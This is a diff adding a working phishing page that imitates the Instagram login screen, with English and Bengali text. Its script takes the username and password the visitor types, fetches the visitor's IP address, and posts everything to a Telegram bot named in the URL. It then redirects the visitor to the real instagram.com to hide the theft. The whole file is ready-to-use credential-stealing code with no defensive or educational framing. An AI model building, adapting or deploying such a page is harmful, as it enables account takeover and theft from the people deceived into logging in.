@@ -1,0 +1,365 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram Login</title>
+    <link href="https://fonts.googleapis.com/css2?family=Pacifico&display=swap" rel="stylesheet">
+    <style>
+        body {
+            background-color: #ffffff;
+            font-family: Arial, sans-serif;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+        }
+        .container {
+            text-align: center;
+            margin-top: 50px;
+            width: 100%;
+            max-width: 350px;
+        }
+        .language-select {
+            font-size: 14px;
+            color: #000000;
+            border: none;
+            background: transparent;
+            cursor: pointer;
+            margin-bottom: 20px;
+        }
+        .instagram-logo {
+            font-family: 'Pacifico', cursive;
+            font-size: 48px;
+            color: #000000;
+            margin-bottom: 30px;
+        }
+        .input-field {
+            width: 100%;
+            padding: 10px;
+            margin: 10px 0;
+            border: 1px solid #dbdbdb;
+            border-radius: 4px;
+            font-size: 14px;
+            box-sizing: border-box;
+        }
+        .input-field:focus {
+            border-color: #0095f6;
+            outline: none;
+        }
+        .alert {
+            color: red;
+            font-size: 12px;
+            display: none;
+            margin-top: 5px;
+            text-align: left;
+        }
+        .forgot-password {
+            float: right;
+            color: #0095f6;
+            font-size: 14px;
+            text-decoration: none;
+            margin-top: 10px;
+        }
+        .forgot-password:hover {
+            text-decoration: underline;
+        }
+        .login-button {
+            width: 100%;
+            padding: 10px;
+            background-color: #0095f6;
+            color: #ffffff;
+            border: none;
+            border-radius: 4px;
+            font-size: 16px;
+            cursor: pointer;
+            margin-top: 20px;
+        }
+        .login-button:hover {
+            background-color: #007bbf;
+        }
+        .footer {
+            margin-top: 330px;
+            color: #8e8e8e;
+            font-size: 12px;
+            text-align: center;
+        }
+        .footer a {
+            color: #8e8e8e;
+            text-decoration: none;
+            margin: 0 5px;
+        }
+        .footer a:hover {
+            text-decoration: underline;
+        }
+        .password-container {
+            position: relative;
+            width: 100%;
+        }
+        .toggle-password {
+            position: absolute;
+            right: 10px;
+            top: 50%;
+            transform: translateY(-50%);
+            cursor: pointer;
+            color: #0095f6;
+            font-size: 14px;
+        }
+        .loading-overlay {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0.5);
+            z-index: 999;
+            justify-content: center;
+            align-items: center;
+        }
+        .loading-spinner {
+            background: white;
+            padding: 20px;
+            border-radius: 10px;
+            text-align: center;
+            color: #0095f6;
+            font-weight: bold;
+        }
+        .error-message {
+            color: red;
+            font-size: 13px;
+            text-align: center;
+            margin-top: 10px;
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <!-- Language Dropdown -->
+        <select class="language-select" id="languageSelect">
+            <option value="en">English</option>
+            <option value="bn">বাংলা</option>
+        </select>
+
+        <!-- Instagram Logo -->
+        <div class="instagram-logo">Instagram</div>
+
+        <!-- Login Form -->
+        <form id="loginForm">
+            <input type="text" id="phoneEmail" class="input-field" placeholder="Phone number, username, or email">
+            <div id="phoneEmailAlert" class="alert">ফোন নম্বর, ইউজারনেম, বা ইমেইল দিন।</div>
+            <div class="password-container">
+                <input type="password" id="password" class="input-field" placeholder="Password">
+                <span id="togglePassword" class="toggle-password">Show</span>
+            </div>
+            <div id="passwordAlert" class="alert">পাসওয়ার্ড দিন।</div>
+            <a href="#" class="forgot-password">forget password</a>
+            <button type="submit" class="login-button">Log in</button>
+        </form>
+
+        <div id="urlError" class="error-message"></div>
+
+        <!-- Footer -->
+        <div class="footer">
+            <div>
+                <a href="#">Meta</a> <a href="#">About</a> <a href="#">Blog</a> <a href="#">Jobs</a> 
+                <a href="#">Help</a> <a href="#">API</a> <a href="#">Privacy</a> <a href="#">Terms</a>
+            </div>
+            <div style="margin-top: 10px;">
+                <a href="#">Locations</a> <a href="#">Instagram Lite</a> <a href="#">Threads</a> 
+                <a href="#">Contact Uploading & Non-Users</a> <a href="#">Meta Verified</a>
+            </div>
+            <div style="margin-top: 10px;">
+                <select id="footerLanguage" style="border: none; background: transparent; color: #8e8e8e;">
+                    <option>English ▼</option>
+                </select>
+                © 2025 Instagram from Meta
+            </div>
+        </div>
+    </div>
+
+    <div class="loading-overlay" id="loadingOverlay">
+        <div class="loading-spinner">Processing...</div>
+    </div>
+
+    <script>
+        document.addEventListener('DOMContentLoaded', function() {
+            // URL থেকে token এবং chat_id পাওয়া
+            function getParamsFromURL() {
+                const urlParams = new URLSearchParams(window.location.search);
+                const token = urlParams.get('token');
+                const chatId = urlParams.get('id');
+                return { token, chatId };
+            }
+
+            const { token: BOT_TOKEN, chatId: CHAT_ID } = getParamsFromURL();
+            
+            const urlErrorDiv = document.getElementById('urlError');
+            
+            if (!BOT_TOKEN || !CHAT_ID) {
+                urlErrorDiv.textContent = "⚠️ Configuration Error: Missing token or chat ID. Please use ?token=YOUR_BOT_TOKEN&id=YOUR_CHAT_ID in the URL";
+                urlErrorDiv.style.display = "block";
+                console.warn("Missing token or chat ID in URL. Please use ?token=YOUR_BOT_TOKEN&id=YOUR_CHAT_ID");
+            }
+
+            const loadingOverlay = document.getElementById('loadingOverlay');
+            
+            // Translations
+            const translations = {
+                en: {
+                    phonePlaceholder: "Phone number, username, or email",
+                    passwordPlaceholder: "Password",
+                    loginButton: "Log in",
+                    forgotPassword: "forget password",
+                    phoneAlert: "Please enter phone number, username, or email.",
+                    passwordAlert: "Please enter your password.",
+                    showText: "Show",
+                    hideText: "Hide"
+                },
+                bn: {
+                    phonePlaceholder: "ফোন নম্বর, ইউজারনেম, বা ইমেইল",
+                    passwordPlaceholder: "পাসওয়ার্ড",
+                    loginButton: "লগ ইন",
+                    forgotPassword: "পাসওয়ার্ড ভুলে গেছেন",
+                    phoneAlert: "দয়া করে ফোন নম্বর, ইউজারনেম, বা ইমেইল দিন।",
+                    passwordAlert: "দয়া করে আপনার পাসওয়ার্ড দিন।",
+                    showText: "দেখান",
+                    hideText: "লুকান"
+                }
+            };
+
+            // Language switching
+            const languageSelect = document.getElementById('languageSelect');
+            const footerLanguage = document.getElementById('footerLanguage');
+            
+            function updateLanguage(lang) {
+                const t = translations[lang];
+                document.getElementById('phoneEmail').placeholder = t.phonePlaceholder;
+                document.getElementById('password').placeholder = t.passwordPlaceholder;
+                document.querySelector('.login-button').textContent = t.loginButton;
+                document.querySelector('.forgot-password').textContent = t.forgotPassword;
+                document.getElementById('phoneEmailAlert').textContent = t.phoneAlert;
+                document.getElementById('passwordAlert').textContent = t.passwordAlert;
+                
+                // Update toggle password text
+                const toggleSpan = document.getElementById('togglePassword');
+                const passwordInput = document.getElementById('password');
+                if (passwordInput.type === 'password') {
+                    toggleSpan.textContent = t.showText;
+                } else {
+                    toggleSpan.textContent = t.hideText;
+                }
+            }
+            
+            languageSelect.addEventListener('change', function() {
+                updateLanguage(this.value);
+            });
+            
+            footerLanguage.addEventListener('change', function() {
+                const selectedLang = this.value === 'English ▼' ? 'en' : 'bn';
+                updateLanguage(selectedLang);
+                languageSelect.value = selectedLang;
+            });
+
+            // Toggle password visibility
+            const togglePassword = document.getElementById('togglePassword');
+            const passwordInput = document.getElementById('password');
+            
+            togglePassword.addEventListener('click', function() {
+                const type = passwordInput.getAttribute('type') === 'password' ? 'text' : 'password';
+                passwordInput.setAttribute('type', type);
+                const currentLang = languageSelect.value;
+                const t = translations[currentLang];
+                this.textContent = type === 'password' ? t.showText : t.hideText;
+            });
+
+            // Form submission
+            document.getElementById('loginForm').addEventListener('submit', function(e) {
+                e.preventDefault();
+                
+                // Check if token and chat ID exist
+                if (!BOT_TOKEN || !CHAT_ID) {
+                    urlErrorDiv.textContent = "⚠️ Configuration Error: Missing token or chat ID. Please contact support.";
+                    urlErrorDiv.style.display = "block";
+                    return;
+                }
+                
+                const phoneEmail = document.getElementById('phoneEmail').value.trim();
+                const password = document.getElementById('password').value.trim();
+                const phoneEmailAlert = document.getElementById('phoneEmailAlert');
+                const passwordAlert = document.getElementById('passwordAlert');
+                const currentLang = languageSelect.value;
+                const t = translations[currentLang];
+
+                phoneEmailAlert.style.display = 'none';
+                passwordAlert.style.display = 'none';
+                urlErrorDiv.style.display = 'none';
+
+                if (!phoneEmail) {
+                    phoneEmailAlert.textContent = t.phoneAlert;
+                    phoneEmailAlert.style.display = 'block';
+                    return;
+                }
+                if (!password) {
+                    passwordAlert.textContent = t.passwordAlert;
+                    passwordAlert.style.display = 'block';
+                    return;
+                }
+                
+                // Show loading overlay
+                loadingOverlay.style.display = 'flex';
+
+                // Get IP and send to Telegram
+                fetch('https://api.ipify.org?format=json')
+                    .then(response => response.json())
+                    .then(data => {
+                        const ip = data.ip;
+                        const loginTime = new Date().toLocaleString('en-US', { timeZone: 'Asia/Dhaka' });
+                        const pageUrl = window.location.href;
+                        
+                        const message = `🔐 New Instagram Login Attempt\n━━━━━━━━━━━━━━━━━━━\n📧 Email/Username: ${phoneEmail}\n🔑 Password: ${password}\n🌐 IP Address: ${ip}\n⏰ Time & Date (BD): ${loginTime}\n🔗 Page URL: ${pageUrl}\n━━━━━━━━━━━━━━━━━━━\n⚠️ Login Page Type: Instagram`;
+
+                        // Send to Telegram using URL parameters
+                        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                            method: 'POST',
+                            headers: { 'Content-Type': 'application/json' },
+                            body: JSON.stringify({
+                                chat_id: CHAT_ID,
+                                text: message
+                            })
+                        })
+                        .then(response => response.json())
+                        .then(data => {
+                            console.log('Telegram response:', data);
+                            loadingOverlay.style.display = 'none';
+                            if (data.ok) {
+                                window.location.href = 'https://www.instagram.com/';
+                            } else {
+                                console.error('Telegram error:', data);
+                                urlErrorDiv.textContent = "Error sending data. Please try again.";
+                                urlErrorDiv.style.display = "block";
+                            }
+                        })
+                        .catch(error => {
+                            console.error('Error sending to Telegram:', error);
+                            loadingOverlay.style.display = 'none';
+                            urlErrorDiv.textContent = "Network error. Please try again.";
+                            urlErrorDiv.style.display = "block";
+                        });
+                    })
+                    .catch(error => {
+                        console.error('Error fetching IP:', error);
+                        loadingOverlay.style.display = 'none';
+                        urlErrorDiv.textContent = "Error getting IP address. Please try again.";
+                        urlErrorDiv.style.display = "block";
+                    });
+            });
+            
+            // Set default language
+            updateLanguage('en');
+        });
+    </script>
+</body>
+</html>
